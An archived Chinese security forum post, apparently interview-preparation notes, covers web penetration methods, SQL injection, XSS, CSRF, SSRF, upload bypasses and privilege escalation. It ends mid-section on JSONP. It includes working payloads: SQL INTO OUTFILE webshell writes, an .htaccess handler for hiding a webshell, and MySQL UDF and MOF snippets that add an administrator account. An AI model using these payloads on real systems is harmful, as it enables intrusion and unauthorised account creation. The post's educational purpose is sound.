@@ -1,0 +1,834 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>安全岗位面经总结(持续维护) · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=19"><i class="dot" style="background:#F1592A"></i>知识分享</a></nav><h1>安全岗位面经总结(持续维护)</h1>
+<div class="summary">2018-04-05　·　25 条回复　·　15,877 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-04-05 23:58</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>网站渗透</h1>
+<h2>思路流程</h2>
+<h3>信息收集</h3>
+<ol>
+<li>服务器的相关信息（真实ip，系统类型，版本，开放端口，WAF等）</li>
+<li>网站指纹识别（包括，cms，cdn，证书等），dns记录</li>
+<li>whois信息，姓名，备案，邮箱，电话反查（邮箱丢社工库，社工准备等）</li>
+<li>子域名收集，旁站，C段等</li>
+<li>google hacking针对化搜索，pdf文件，中间件版本，弱口令扫描等</li>
+<li>扫描网站目录结构，爆后台，网站banner，测试文件，备份等敏感文件泄漏等</li>
+<li>传输协议，通用漏洞，exp，github源码等</li>
+</ol>
+<h3>漏洞挖掘</h3>
+<ol>
+<li>浏览网站，看看网站规模，功能，特点等</li>
+<li>端口，弱口令，目录等扫描,对响应的端口进行漏洞探测，比如 rsync,心脏出血，mysql,ftp,ssh弱口令等。</li>
+<li>XSS，SQL注入，上传，命令注入，CSRF，cookie安全检测，敏感信息，通信数据传输，暴力破解，任意文件上传，越权访问，未授权访问，目录遍历，文件 包含，重放攻击（短信轰炸），服务器漏洞检测，最后使用漏扫工具等</li>
+</ol>
+<h3>漏洞利用 | 权限提升</h3>
+<ul>
+<li>mysql提权，serv-u提权，oracle提权</li>
+<li>windows 溢出提权</li>
+<li>linux脏牛,内核漏洞提权e</li>
+</ul>
+<h3>清除测试数据 | 输出报告</h3>
+<p>i 日志、测试数据的清理<br>
+ii 总结，输出渗透测试报告，附修复方案</p>
+<h3>复测</h3>
+<p>验证并发现是否有新漏洞，输出报告，归档</p>
+<h2>问题</h2>
+<h3>在渗透过程中，收集目标站注册人邮箱对我们有什么价值？</h3>
+<p>丢社工库里看看有没有泄露密码，然后尝试用泄露的密码进行登录后台。</p>
+<p>用邮箱做关键词进行丢进搜索引擎。<br>
+利用搜索到的关联信息找出其他邮箱进而得到常用社交账号。<br>
+社工找出社交账号，里面或许会找出管理员设置密码的习惯 。<br>
+利用已有信息生成专用字典。</p>
+<h3>判断出网站的CMS对渗透有什么意义？</h3>
+<p>查找网上已曝光的程序漏洞。<br>
+如果开源，还能下载相对应的源码进行代码审计。</p>
+<h3>渗透时扫目录的意义</h3>
+<p>敏感文件、二级目录扫描<br>
+站长的误操作比如：网站备份的压缩文件、说明.txt、二级目录可能存放着其他站点</p>
+<h3>目前已知哪些版本的容器有解析漏洞，具体举例。</h3>
+<h4>IIS 6.0</h4>
+<pre><code>/xx.asp/xx.jpg "xx.asp"是文件夹名
+</code></pre>
+<h4>IIS 7.0/7.5</h4>
+<p>默认Fast-CGI开启，直接在url中图片地址后面输入/1.php，会把正常图片当成php解析</p>
+<h4>Nginx</h4>
+<pre><code>版本小于等于0.8.37，利用方法和IIS 7.0/7.5一样，Fast-CGI关闭情况下也可利用。
+空字节代码 xxx.jpg.php
+</code></pre>
+<h4>Apache1.x、2.x</h4>
+<pre><code>上传的文件命名为：test.php.x1.x2.x3，Apache是从右往左判断后缀
+</code></pre>
+<h4>lighttpd</h4>
+<pre><code>xx.jpg/xx.php
+</code></pre>
+<h3>如何手工快速判断目标站是windows还是linux服务器？</h3>
+<p>linux大小写敏感,windows大小写不敏感。</p>
+<h3>为何一个mysql数据库的站，只有一个80端口开放？</h3>
+<p>改了端口,站库分离,3306不对外网开放,防火墙拦截</p>
+<h3>看到编辑器，应该先做什么？</h3>
+<p>查看编辑器的名称版本,然后搜索公开的漏洞。</p>
+<h3>拿到一个webshell发现网站根目录下有.htaccess文件，我们能做什么？</h3>
+<p>能做的事情很多，用隐藏网马来举例子：<br>
+插入<br>
+<code>&lt;FilesMatch "xxx.jpg"&gt; SetHandler application/x-httpd-php &lt;/FilesMatch&gt;</code><br>
+.jpg文件会被解析成.php文件。</p>
+<h3>提权时选择可读写目录，为何尽量不用带空格的目录？</h3>
+<p>exp执行一般需要空格界定参数</p>
+<h3>后台修改管理员密码处，原密码显示为*。你觉得该怎样实现读出这个用户的密码？</h3>
+<p>审查元素 把密码处的password属性改成text就明文显示了</p>
+<h3>为什么aspx木马权限比asp大</h3>
+<p>aspx使用的是.net技术。IIS 中默认不支持，ASP只是脚本语言而已。入侵的时候asp的木马一般是guest权限…APSX的木马一般是users权限</p>
+<h3>如何绕过waf</h3>
+<ul>
+<li>大小写转换法</li>
+<li>干扰字符 <code>/*!*/</code>
+</li>
+<li>编码 base64 unicode hex url ascll</li>
+<li>复参数</li>
+</ul>
+<h3>常见端口</h3>
+<p>3306 mysql<br>
+1433 mssql<br>
+1521 oracle<br>
+5432 postgresql<br>
+6379 redis<br>
+27017 mongodb<br>
+8080 tomcat/resin/jetty<br>
+137 samba<br>
+5900 vnc</p>
+<h2>如何向服务器写入webshell</h2>
+<ul>
+<li>各种上传漏洞</li>
+<li>mysql具有写入权限,用sql语句写入shell</li>
+<li>http put方法</li>
+</ul>
+<h1>Sql注入</h1>
+<h2>SQL注入原理</h2>
+<p>a. SQL（结构化语句查询）<br>
+b. 提交参数（调用数据库查询）的地方是用户可控的，并未做任何过滤处理<br>
+c. 数字型，字符型，搜索型，POST注入，Cookie注入，延时注入，盲注等</p>
+<h2>SQL注入防护</h2>
+<p>1、使用安全的API<br>
+2、对输入的特殊字符进行Escape转义处理<br>
+3、使用白名单来规范化输入验证方法<br>
+4、对客户端输入进行控制，不允许输入SQL注入相关的特殊字符<br>
+5、服务器端在提交数据库进行SQL查询之前，对特殊字符进行过滤、转义、替换、删除。<br>
+6. 规范编码,字符集</p>
+<h3>为什么参数化查询可以防止sql注入</h3>
+<p>原理:</p>
+<p>使用参数化查询数据库服务器不会把参数的内容当作sql指令的一部分来执行，是在数据库完成sql指令的编译后才套用参数运行</p>
+<p>简单的说:<br>
+参数化能防注入的原因在于,语句是语句，参数是参数，参数的值并不是语句的一部分，数据库只按语句的语义跑</p>
+<h2>SQL头注入点</h2>
+<pre><code>UA
+REFERER
+COOKIE
+IP
+</code></pre>
+<h2>盲注是什么？怎么盲注？</h2>
+<p>盲注是在SQL注入攻击过程中，服务器关闭了错误回显，我们单纯通过服务器返回内容的变化来判断是否存在SQL注入和利用的方式。盲注的手段有两种，一个是通过页面的返回内容是否正确(boolean-based)，来验证是否存在注入。一个是通过sql语句处理时间的不同来判断是否存在注入(time-based)，在这里，可以用benchmark，sleep等造成延时效果的函数，也可以通过构造大笛卡儿积的联合查询表来达到延时的目的。</p>
+<h2>宽字节注入产生原理以及根本原因</h2>
+<h3>产生原理</h3>
+<p>在数据库使用了宽字符集而WEB中没考虑这个问题的情况下，在WEB层，由于0XBF27是两个字符，在PHP中比如addslash和magic_quotes_gpc开启时，由于会对0x27单引号进行转义，因此0xbf27会变成0xbf5c27,而数据进入数据库中时，由于0XBF5C是一个另外的字符，因此\转义符号会被前面的bf带着"吃掉"，单引号由此逃逸出来可以用来闭合语句。</p>
+<h3>在哪里编码</h3>
+<h3>根本原因</h3>
+<p>character_set_client(客户端的字符集)和character_set_connection(连接层的字符集)不同,或转换函数如，iconv、mb_convert_encoding使用不当。</p>
+<h3>解决办法</h3>
+<p>统一数据库、Web应用、操作系统所使用的字符集，避免解析产生差异，最好都设置为UTF-8。<br>
+或对数据进行正确的转义，如mysql_real_escape_string+mysql_set_charset的使用。</p>
+<h2>sql里面只有update怎么利用</h2>
+<p>先理解这句 SQL</p>
+<pre><code>UPDATE user SET password='MD5($password)', homepage='$homepage' WHERE id='$id'
+</code></pre>
+<p>如果此 SQL 被修改成以下形式，就实现了注入</p>
+<p>1：修改 homepage 值为<code>http://4ngel.net', userlevel='3</code></p>
+<p>之后 SQL 语句变为</p>
+<pre><code>UPDATE user SET password='mypass', homepage='http://4ngel.net', userlevel='3' WHERE id='$id'
+</code></pre>
+<p>userlevel 为用户级别</p>
+<p>2:修改 password 值为<code>mypass)' WHERE username='admin'#</code></p>
+<p>之后 SQL 语句变为</p>
+<pre><code>UPDATE user SET password='MD5(mypass)' WHERE username='admin'#)', homepage='$homepage' WHERE id='$id'
+</code></pre>
+<p>3：修改 id 值为<code>' OR username='admin'</code><br>
+之后 SQL 语句变为</p>
+<pre><code>UPDATE user SET password='MD5($password)', homepage='$homepage' WHERE id='' OR username='admin'
+</code></pre>
+<h2>sql如何写shell/单引号被过滤怎么办</h2>
+<p>写shell: root权限，GPC关闭，知道文件路径<br>
+outfile函数</p>
+<pre><code>`http://127.0.0.1:81/sqli.php?id=1 into outfile 'C:\\wamp64\\www\\phpinfo.php' FIELDS TERMINATED BY '&lt;?php phpinfo(); ?&gt;'`
+
+`http://127.0.0.1:81/sqli.php?id=-1 union select 1,0x3c3f70687020706870696e666f28293b203f3e,3,4 into outfile 'C:\\wamp64\\www\\phpinfo.php'`
+</code></pre>
+<p>宽字节注入</p>
+<h2>代替空格的方法</h2>
+<p>%0a、%0b、%a0 等<br>
+/**/ 等注释符<br>
+&lt;&gt;</p>
+<h2>mysql的网站注入，5.0以上和5.0以下有什么区别？</h2>
+<p>5.0以下没有information_schema这个系统表，无法列表名等，只能暴力跑表名。</p>
+<p>5.0以下是多用户单操作，5.0以上是多用户多操做。</p>
+<h2>mysql和sqlserver注入时候的区别</h2>
+<h2>发现 demo.jsp?uid=110 注入点，你有哪几种思路获取 webshell，哪种是优选？</h2>
+<p>有写入权限的，构造联合查询语句使用using INTO OUTFILE，可以将查询的输出重定向到系统的文件中，这样去写入 WebShell<br>
+使用 sqlmap –os-shell 原理和上面一种相同，来直接获得一个 Shell，这样效率更高<br>
+通过构造联合查询语句得到网站管理员的账户和密码，然后扫后台登录后台，再在后台通过改包上传等方法上传 Shell</p>
+<h2>某个防注入系统，如何渗透</h2>
+<pre><code>系统检测到你有非法注入的行为。
+已记录您的ip xx.xx.xx.xx
+时间:2016:01-23
+提交页面:test.asp?id=15
+提交内容:and 1=1
+如何利用这个防注入系统拿shell？
+</code></pre>
+<p>如何利用这个防注入系统拿shell？</p>
+<p>在URL里面直接提交一句话，这样网站就把你的一句话也记录进数据库文件了 这个时候可以尝试寻找网站的配置文件 直接上菜刀链接</p>
+<h2>如何突破注入时字符被转义？</h2>
+<p>宽字符注入<br>
+hex编码绕过</p>
+<h2>mysql注入点，用工具对目标站直接写入一句话，需要哪些条件？</h2>
+<p>root权限以及网站的绝对路径。</p>
+<h2>如果sleep和benchmark关键字被过滤掉了该怎么办？</h2>
+<p>1.让两个非常大的数据表做笛卡尔积产生大量的计算从而产生时间延迟</p>
+<p>2.如果服务器端采用长连接的话可以利用Mysql的锁机制即Get_lock()</p>
+<p>3.利用复杂的正则表达式去匹配一个超长字符串来产生时间延迟</p>
+<h2>未知列名情况下的注入利用</h2>
+<p><em>果在利用SQL注入的时候遇到了WAF（安全狗3.5版本会直接拦截关键字information_shema），从而无法获取数据表的列名，这时该怎么利用漏洞呢？</em></p>
+<p>利用虚表获取数据</p>
+<h1>XSS</h1>
+<h2>XSS原理</h2>
+<h3>反射型</h3>
+<p>用户提交的数据中可以构造代码来执行，从而实现窃取用户信息等攻击。<br>
+需要诱使用户“点击”一个恶意链接，才能攻击成功</p>
+<h3>储存型</h3>
+<p>存储型XSS会把用户输入的数据“存储”在服务器端。<br>
+这种XSS具有很强的稳定性。</p>
+<h3>DOM型</h3>
+<p>通过修改页面的DOM节点形成的XSS，称之为DOM Based XSS。</p>
+<h2>DOM型和反射型的区别</h2>
+<p>反射型XSS：通过诱导用户点击，我们构造好的恶意payload才会触发的XSS。<br>
+反射型XSS的检测我们在每次请求带payload的链接时页面应该是会带有特定的畸形数据的。<br>
+DOM型：通过修改页面的DOM节点形成的XSS。<br>
+DOM-based XSS由于是通过js代码进行dom操作产生的XSS，所以在请求的响应中我们甚至不一定会得到相应的畸形数据。<br>
+根本区别在我看来是输出点的不同。</p>
+<h2>DOM型XSS 自动化测试或人工测试</h2>
+<p>人工测试思路：找到类似document.write、innerHTML赋值、outterHTML赋值、window.location操作、写javascript:后内容、eval、setTimeout 、setInterval 等直接执行之类的函数点。找到其变量，回溯变量来源观察是否可控，是否经过安全函数。<br>
+自动化测试参看道哥的博客，思路是从输入入手，观察变量传递的过程，最终检查是否有在危险函数输出，中途是否有经过安全函数。但是这样就需要有一个javascript解析器，否则会漏掉一些通过js执行带入的部分内容。</p>
+<p>在回答这段问题的时候，由于平时对客户的检测中，基本是凭借不同功能点的功能加上经验和直觉来进行检测，对不同类型的XSS检测方式实际上并没有太过细分的标准化检测方式，所以回答的很烂。。。</p>
+<h2>如何快速发现xss位置</h2>
+<h2>对于XSS怎么修补建议</h2>
+<p>输入点检查：对用户输入的数据进行合法性检查，使用filter过滤敏感字符或对进行编码转义，针对特定类型数据进行格式检查。针对输入点的检查最好放在服务器端实现。</p>
+<p>输出点检查：对变量输出到HTML页面中时，对输出内容进行编码转义，输出在HTML中时，对其进行HTMLEncode，如果输出在Javascript脚本中时，对其进行JavascriptEncode。<br>
+对使用JavascriptEncode的变量都放在引号中并转义危险字符，data部分就无法逃逸出引号外成为code的一部分。还可以使用更加严格的方法，对所有数字字母之外的字符都使用十六进制编码。此外，要注意在浏览器中，HTML的解析会优先于Javascript的解析，编码的方式也需要考虑清楚，针对不同的输出点，我们防御XSS的方法可能会不同，这点可能在之后的文章会做下总结。</p>
+<p>除此之外，还有做HTTPOnly对Cookie劫持做限制。</p>
+<h2>XSS蠕虫的产生条件</h2>
+<p>正常情况下，一个是产生XSS点的页面不属于self页面，用户之间产生交互行为的页面，都可能造成XSS Worm的产生。<strong>不一定需要</strong>存储型XSS</p>
+<h1>CSRF</h1>
+<h2>CSRF原理</h2>
+<p>CSRF是跨站请求伪造攻击，由客户端发起,是由于没有在关键操作执行时进行是否由用户自愿发起的确认</p>
+<h2>防御</h2>
+<ul>
+<li>验证Referer</li>
+<li>添加token</li>
+</ul>
+<h2>token和referer做横向对比，谁安全等级高？</h2>
+<p>token安全等级更高，因为并不是任何服务器都可以取得referer，如果从HTTPS跳到HTTP，也不会发送referer。并且FLASH一些版本中可以自定义referer。<br>
+但是token的话，要保证其足够随机且不可泄露。(不可预测性原则)</p>
+<h2>对referer的验证，从什么角度去做？如果做，怎么杜绝问题</h2>
+<p>对header中的referer的验证，一个是空referer，一个是referer过滤或者检测不完善。<br>
+为了杜绝这种问题，在验证的白名单中，正则规则应当写完善。</p>
+<h2>针对token，对token测试会注意哪方面内容，会对token的哪方面进行测试？</h2>
+<p>引用一段请教前辈的回答：</p>
+<pre><code>针对token的攻击，一是对它本身的攻击，重放测试一次性、分析加密规则、校验方式是否正确等，二是结合信息泄露漏洞对它的获取，结合着发起组合攻击
+信息泄露有可能是缓存、日志、get，也有可能是利用跨站
+很多跳转登录的都依赖token，有一个跳转漏洞加反射型跨站就可以组合成登录劫持了
+另外也可以结合着其它业务来描述token的安全性及设计不好怎么被绕过比如抢红包业务之类的
+</code></pre>
+<h1>SSRF</h1>
+<p>SSRF(Server-Side Request Forgery:服务器端请求伪造) 是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF攻击的目标是从外网无法访问的内部系统。（正是因为它是由服务端发起的，所以它能够请求到与它相连而与外网隔离的内部系统）</p>
+<p>SSRF 形成的原因大都是由于服务端提供了从其他服务器应用获取数据的功能且没有对目标地址做过滤与限制。比如从指定URL地址获取网页文本内容，加载指定地址的图片，下载等等。</p>
+<h2>检测</h2>
+<p>SSRF漏洞的验证方法：</p>
+<p>1）因为SSRF漏洞是让服务器发送请求的安全漏洞，所以我们就可以通过抓包分析发送的请求是否是由服务器的发送的，从而来判断是否存在SSRF漏洞</p>
+<p>2）在页面源码中查找访问的资源地址 ，如果该资源地址类型为 <a href="http://www.baidu.com/xxx.php?image=%EF%BC%88%E5%9C%B0%E5%9D%80%EF%BC%89%E7%9A%84%E5%B0%B1%E5%8F%AF%E8%83%BD%E5%AD%98%E5%9C%A8SSRF%E6%BC%8F%E6%B4%9E" rel="noopener noreferrer nofollow ugc">www.baidu.com/xxx.php?image=（地址）的就可能存在SSRF漏洞</a></p>
+<h2>SSRF漏洞的成因 防御 绕过</h2>
+<p>成因：模拟服务器对其他服务器资源进行请求，没有做合法性验证。<br>
+利用：构造恶意内网IP做探测，或者使用其余所支持的协议对其余服务进行攻击。<br>
+防御：禁止跳转，限制协议，内外网限制，URL限制。<br>
+绕过：使用不同协议，针对IP，IP格式的绕过，针对URL，恶意URL增添其他字符，@之类的。301跳转+dns rebindding。</p>
+<h1>上传</h1>
+<h2>文件上传漏洞原理</h2>
+<p>由于程序员在对用户文件上传部分的控制不足或者处理缺陷，而导致用户可以越过其本身权限向服务器上传可执行的动态脚本文件</p>
+<h2>常见的上传绕过方式</h2>
+<ul>
+<li>前端js验证：禁用js/burp改包</li>
+<li>大小写</li>
+<li>双重后缀名</li>
+<li>过滤绕过 pphphp-&gt;php</li>
+</ul>
+<h2>防护</h2>
+<ul>
+<li>文件上传目录设置为不可执行</li>
+<li>使用白名单判断文件上传类型</li>
+<li>用随机数改写文件名和路径</li>
+</ul>
+<h2>审查上传点的元素有什么意义？</h2>
+<p>有些站点的上传文件类型的限制是在前端实现的，这时只要增加上传类型就能突破限制了。</p>
+<h1>文件包含</h1>
+<h2>原理</h2>
+<p>引入一段用户能控制的脚本或代码，并让服务器端执行<br>
+（1）include()等函数通过动态变量的方式引入需要包含的文件；<br>
+（2）用户能够控制该动态变量。</p>
+<h2>导致文件包含的函数</h2>
+<p>PHP：include(), include_once(), require(), re-quire_once(), fopen(), readfile(), …<br>
+JSP/Servlet：ava.io.File(), java.io.Fil-eReader(), …<br>
+ASP：include file, include virtual,</p>
+<h2>本地文件包含</h2>
+<p>能够打开并包含本地文件的漏洞，被称为本地文件包含漏洞</p>
+<h1>XXE</h1>
+<h1>逻辑漏洞</h1>
+<h2>金融行业常见逻辑漏洞</h2>
+<p>单针对金融业务的<br>
+主要是数据的篡改(涉及金融数据，或部分业务的判断数据)，由竞争条件或者设计不当引起的薅羊毛，交易/订单信息泄露，水平越权对别人的账户查看或恶意操作，交易或业务步骤绕过。</p>
+<h1>溢出</h1>
+<h1>中间人攻击</h1>
+<p>中间人攻击是一个（缺乏）相互认证的攻击；由于客户端与服务器之间在SSL握手的过程中缺乏相互认证而造成的漏洞</p>
+<p>防御中间人攻击的方案通常基于一下几种技术</p>
+<p>1.公钥基础建设PKI<br>
+使用PKI相互认证机制，客户端验证服务器，服务器验证客户端；上述两个例子中都是只验证服务器，这样就造成了SSL握手环节的漏洞，而如果使用相互认证的的话，基本可以更强力的相互认证</p>
+<p>2.延迟测试</p>
+<p>使用复杂加密哈希函数进行计算以造成数十秒的延迟；如果双方通常情况下都要花费20秒来计算，并且整个通讯花费了60秒计算才到达对方，这就能表明存在第三方中间人。</p>
+<p>3.使用其他形式的密钥交换形式</p>
+<h2>ARP欺骗</h2>
+<h3>原理:</h3>
+<p>每台主机都有一个ARP缓存表，缓存表中记录了IP地址与MAC地址的对应关系，而局域网数据传输依靠的是MAC地址。<br>
+在ARP缓存表机制存在一个缺陷，就是当请求主机收到ARP应答包后，不会去验证自己是否向对方主机发送过ARP请求包，就直接把这个返回包中的IP地址与MAC地址的对应关系保存进ARP缓存表中，如果原有相同IP对应关系，原有的则会被替换。这样攻击者就有了偷听主机传输的数据的可能</p>
+<h3>防护</h3>
+<p>1.在主机绑定网关MAC与IP地址为静态（默认为动态），命令：arp -s 网关IP 网关MAC</p>
+<p>2.在网关绑定主机MAC与IP地址</p>
+<p>3.使用ARP防火墙</p>
+<h1>DDOS</h1>
+<h2>Ddos原理</h2>
+<p>利用合理的请求造成资源过载，导致服务不可用</p>
+<h3>syn洪流的原理</h3>
+<p>伪造大量的源IP地址，分别向服务器端发送大量的SYN包，此时服务器端会返回SYN/ACK包，因为源地址是伪造的，所以伪造的IP并不会应答，服务器端没有收到伪造IP的回应，会重试3～5次并且等待一个SYNTime（一般为30秒至2分钟），如果超时则丢弃这个连接。攻击者大量发送这种伪造源地址的SYN请求，服务器端将会消耗非常多的资源（CPU和内存）来处理这种半连接，同时还要不断地对这些IP进行SYN+ACK重试。最后的结果是服务器无暇理睬正常的连接请求，导致拒绝服务。</p>
+<h3>CC攻击原理</h3>
+<p>对一些消耗资源较大的应用页面不断发起正常的请求，以达到消耗服务端资源的目的。</p>
+<h2>DDOS防护</h2>
+<p>SYN Cookie/SYN Proxy、safereset等算法。SYN Cookie的主要思想是为每一个IP地址分配一个“Cookie”，并统计每个IP地址的访问频率。如果在短时间内收到大量的来自同一个IP地址的数据包，则认为受到攻击，之后来自这个IP地址的包将被丢弃。</p>
+<h1>提权</h1>
+<h2>mysql两种提权方式</h2>
+<p>udf提权,mof提权</p>
+<h3>Mysql_UDF提权</h3>
+<p>要求:<br>
+1.目标系统是Windows(Win2000,XP,Win2003)；<br>
+2.拥有MYSQL的某个用户账号，此账号必须有对mysql的insert和delete权限以创建和抛弃函数<br>
+3.有root账号密码<br>
+导出udf:<br>
+MYSQL 5.1以上版本，必须要把udf.dll文件放到MYSQL安装目录下的lib\plugin文件夹下才能创建自定义函数<br>
+可以再mysql里输入<br>
+<code>select @@basedir</code><br>
+<code>show variables like ‘%plugins%’</code>   寻找mysql安装路径<br>
+提权:</p>
+<p>使用SQL语句创建功能函数。语法：Create Function 函数名（函数名只能为下面列表中的其中之一）returns string soname ‘导出的DLL路径’；</p>
+<pre><code>create function cmdshell returns string soname ‘udf.dll’
+select cmdshell(‘net user arsch arsch /add’);
+select cmdshell(‘net localgroup administrators arsch /add’);
+ 
+drop function cmdshell;
+</code></pre>
+<p>该目录默认是不存在的，这就需要我们使用webshell找到MYSQL的安装目录，并在安装目录下创建lib\plugin文件夹，然后将udf.dll文件导出到该目录即可。</p>
+<h3>Mysql mof提权</h3>
+<pre><code>#pragma namespace("\\\\.\\root\\subscription")
+ 
+instance of __EventFilter as $EventFilter
+{
+    EventNamespace = "Root\\Cimv2";
+    Name  = "filtP2";
+    Query = "Select * From __InstanceModificationEvent "
+            "Where TargetInstance Isa \"Win32_LocalTime\" "
+            "And TargetInstance.Second = 5";
+    QueryLanguage = "WQL";
+};
+ 
+instance of ActiveScriptEventConsumer as $Consumer
+{
+    Name = "consPCSV2";
+    ScriptingEngine = "JScript";
+    ScriptText =
+    "var WSH = new ActiveXObject(\"WScript.Shell\")\nWSH.run(\"net.exe user waitalone waitalone.cn /add\")";
+};
+ 
+instance of __FilterToConsumerBinding
+{
+    Consumer   = $Consumer;
+    Filter = $EventFilter;
+};
+</code></pre>
+<p>其中的第18行的命令，上传前请自己更改。</p>
+<p>2、执行load_file及into dumpfile把文件导出到正确的位置即可。</p>
+<pre><code>select load file('c:/wmpub/nullevt.mof') into dumpfile 'c:/windows/system32/wbem/mof/nullevt.mov'
+</code></pre>
+<p>执行成功后，即可添加一个普通用户，然后你可以更改命令，再上传导出执行把用户提升到管理员权限，然后3389连接之就ok了。</p>
+<h1>特殊漏洞</h1>
+<h2>Struts2-045</h2>
+<h2>Redis未授权访问</h2>
+<h3>产生原因</h3>
+<p>Redis 默认情况下，会绑定在 0.0.0.0:6379，这样将会将 Redis 服务暴露到公网上，如果在没有开启认证的情况下，可以导致任意用户在可以访问目标服务器的情况下未授权访问 Redis 以及读取 Redis 的数据。攻击者在未授权访问 Redis 的情况下可以利用 Redis 的相关方法，可以成功在 Redis 服务器上写入公钥，进而可以使用对应私钥直接登录目标服务器</p>
+<h3>利用条件和方法</h3>
+<p>条件:</p>
+<ol>
+<li>redis服务以root账户运行</li>
+<li>redis无密码或弱密码进行认证</li>
+<li>redis监听在0.0.0.0公网上</li>
+</ol>
+<p>方法:</p>
+<ul>
+<li>通过 Redis 的 INFO 命令, 可以查看服务器相关的参数和敏感信息, 为攻击者的后续渗透做铺垫</li>
+<li>上传SSH公钥获得SSH登录权限</li>
+<li>通过crontab反弹shell</li>
+<li>slave主从模式利用</li>
+</ul>
+<h3>修复</h3>
+<ul>
+<li>密码验证</li>
+<li>降权运行</li>
+<li>限制ip/修改端口</li>
+</ul>
+<h2>Jenkins未授权访问</h2>
+<p>攻击者通过未授权访问进入脚本命令执行界面执行攻击指令</p>
+<p><code>println "ifconfig -a".execute().text</code> 执行一些系统命令,利用wget下载webshell</p>
+<h2>MongoDB未授权访问</h2>
+<p>开启MongoDB服务时不添加任何参数时,默认是没有权限验证的,而且可以远程访问数据库，登录的用户可以通过默认端口无需密码对数据库进行增、删、改、查等任意高危操作。</p>
+<h3>防护</h3>
+<p>1、为MongoDB添加认证：<br>
+1)MongoDB启动时添加–auth参数<br>
+2)给MongoDB添加用户：<br>
+use admin #使用admin库<br>
+db.addUser(“root”, “123456”) #添加用户名root密码123456的用户<br>
+db.auth(“root”,“123456”) #验证下是否添加成功，返回1说明成功<br>
+2、禁用HTTP和REST端口<br>
+MongoDB自身带有一个HTTP服务和并支持REST接口。在2.6以后这些接口默认是关闭的。mongoDB默认会使用默认端口监听web服务，一般不需要通过web方式进行远程管理，建议禁用。修改配置文件或在启动的时候选择–nohttpinterface 参数nohttpinterface=false<br>
+3、限制绑定IP<br>
+启动时加入参数<br>
+–bind_ip 127.0.0.1<br>
+或在/etc/mongodb.conf文件中添加以下内容：<br>
+bind_ip = 127.0.0.1</p>
+<h2>Memcache未授权访问</h2>
+<p>Memcached是一套常用的key-value缓存系统，由于它本身没有权限控制模块，所以对公网开放的Memcache服务很容易被攻击者扫描发现，攻击者通过命令交互可直接读取Memcached中的敏感信息。</p>
+<h3>利用</h3>
+<p>1、登录机器执行netstat -an |more命令查看端口监听情况。回显0.0.0.0:11211表示在所有网卡进行监听，存在memcached未授权访问漏洞。</p>
+<p>2、telnet  11211，或nc -vv  11211，提示连接成功表示漏洞存在</p>
+<h3>漏洞加固</h3>
+<ul>
+<li>1、设置memchached只允许本地访问</li>
+<li>2、禁止外网访问Memcached 11211端口</li>
+<li>3、编译时加上–enable-sasl，启用SASL认证</li>
+</ul>
+<h2>FFMPEG 本地文件读取漏洞</h2>
+<h3>原理</h3>
+<p>通过调用加密API将payload加密放入一个会被执行的段字节中。但是具体回答工程中我只回答道了SSRF老洞，m3u8头，偏移量，加密。</p>
+<h1>安全知识</h1>
+<h2>WEB</h2>
+<h3>常用WEB开发JAVA框架</h3>
+<p>STRUTS,SPRING<br>
+常见的java框架漏洞<br>
+其实面试官问这个问题的时候我不太清楚他要问什么，我提到struts的045 048，java常见反序列化。<br>
+045 错误处理引入了ognl表达式<br>
+048 封装action的过程中有一步调用getstackvalue递归获取ognl表达式<br>
+反序列化 操作对象，通过手段引入。apache common的反射机制、readobject的重写，其实具体的我也记不清楚。。。然后这部分就结束了</p>
+<h3>同源策略</h3>
+<p>同源策略限制不同源对当前document的属性内容进行读取或设置。<br>
+不同源的区分：协议、域名、子域名、IP、端口，以上有不同时即不同源。</p>
+<h3>Jsonp安全攻防技术，怎么写Jsonp的攻击页面？</h3>
+<h4>涉及到Jsonp的安全攻防内容</h4>
+<p>JSON劫持、Callback可定义、JSONP内容可定义、Content-type不为json。</p>
+<h4>攻击页面</h4>
+<p>JSON劫持，跨域劫持敏感信息，页面类似于</p>
